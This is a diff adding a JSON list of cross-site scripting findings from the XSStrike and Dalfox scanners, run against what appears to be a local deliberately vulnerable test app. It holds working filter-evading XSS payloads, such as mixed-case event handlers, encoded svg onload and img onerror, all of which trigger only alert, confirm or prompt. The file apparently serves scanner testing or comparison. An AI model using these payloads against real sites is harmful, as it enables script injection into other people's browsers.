@@ -1,0 +1,224 @@
+[
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/js6_sq",
+    "parameter": "in",
+    "payload": "<a/+/OnMoUSeovEr%0d=%0d(prompt)``>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/doubq1",
+    "parameter": "in",
+    "payload": "<d3v%0dONMousEOVer%09=%09confirm()%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/textarea2",
+    "parameter": "in",
+    "payload": "<d3V%09oNMOUsEOver%0d=%0dconfirm()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/enc2",
+    "parameter": "in",
+    "payload": "\\\";confirm()//",
+    "confidence": 6,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover",
+    "parameter": "in",
+    "payload": "\"><a%0aonmouSeOVer+=+(confirm)()>v3dm0s",
+    "confidence": 9,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/js_script_close",
+    "parameter": "in",
+    "payload": "<d3v%0doNMOUSEoVeR%0a=%0aconfirm()%0dx>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/textarea1",
+    "parameter": "in",
+    "payload": "<HTMl%0doNPOintEREnTeR+=+confirm()%0dx>",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/js3_notags",
+    "parameter": "in",
+    "payload": "<dETailS%09oNtogGLe+=+(confirm)()>",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/basic_in_tag",
+    "parameter": "in",
+    "payload": "<D3v%0aONmOUseOVER%0a=%0aconfirm()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/raw1",
+    "parameter": "in",
+    "payload": "<D3v%09OnpOinTerENtEr%0d=%0dconfirm()%0dx//v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted",
+    "parameter": "in",
+    "payload": "><a/+/OnpoiNTERenter+=+[8].find(confirm)>v3dm0s",
+    "confidence": 9,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/js3",
+    "parameter": "in",
+    "payload": "<d3v%0doNPoINTErenter%0a=%0a(confirm)()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/js4_dq",
+    "parameter": "in",
+    "payload": "<A%09onpOintErenteR%09=%09(prompt)``>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "url": "http://127.0.0.1:7000/xss/reflect/full1",
+    "parameter": "in",
+    "payload": "<D3V%0aOnMoUsEovER%0a=%0aconfirm()>v3dm0s",
+    "confidence": 10,
+    "mode": "crawl",
+    "source": "XSStrike"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/dom/domwrite?in=%3Balert%281%29%3B",
+    "parameter": "",
+    "payload": "",
+    "type": "V",
+    "severity": "High",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/dom/domwrite?in=%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%601%60%3E",
+    "parameter": "",
+    "payload": "",
+    "type": "V",
+    "severity": "High",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover_unquoted?in=changeme5%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f",
+    "parameter": "in",
+    "payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "type": "V",
+    "severity": "High",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%22%3Easd",
+    "parameter": "in",
+    "payload": "\">asd",
+    "type": "R",
+    "severity": "Medium",
+    "evidence": "7 line:  put value=\"changeme4\">asd\" name=\"in\" size=\"40\"><BR>",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%3Easd",
+    "parameter": "in",
+    "payload": "'>asd",
+    "type": "R",
+    "severity": "Medium",
+    "evidence": "7 line:  put value=\"changeme4'>asd\" name=\"in\" size=\"40\"><BR>",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fonload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f",
+    "parameter": "in",
+    "payload": "'\"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "type": "R",
+    "severity": "Medium",
+    "evidence": "7 line:  put value=\"changeme4'\"><svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f\"",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/onmouseover?in=changeme4%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f",
+    "parameter": "in",
+    "payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "type": "V",
+    "severity": "High",
+    "evidence": "7 line:  put value=\"changeme4'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/full1?in=change_me%27%3E%3CsVg%2Fonload%3Dalert%281%29+id%3Ddalfox%3E",
+    "parameter": "in",
+    "payload": "'><sVg/onload=alert(1) id=dalfox>",
+    "type": "V",
+    "severity": "High",
+    "evidence": "6 line:  &quot; is: change_me'><sVg/onload=alert(1) id=dalfox>",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/doubq1?in=change_me2%27%22%3E%3Csvg%2Fclass%3Ddalfox+onload%3D%26%2397%26%23108%26%23101%26%23114%26%2300116%26%2340%26%2341%26%23x2f%26%23x2f",
+    "parameter": "in",
+    "payload": "'\"><svg/class=dalfox onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f",
+    "type": "V",
+    "severity": "High",
+    "evidence": "",
+    "cwe": "CWE-79",
+    "method": "GET"
+  },
+  {
+    "source": "Dalfox",
+    "url": "http://127.0.0.1:7000/xss/reflect/basic?in=2change%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E",
+    "parameter": "in",
+    "payload": "'\"><img/src/onerror=.1|alert`` class=dalfox>",
+    "type": "V",
+    "severity": "High",
+    "evidence": "1 line:  2change'\"><img/src/onerror=.1|alert`` class=dalfox>",
+    "cwe": "CWE-79",
+    "method": "GET"
+  }
+]
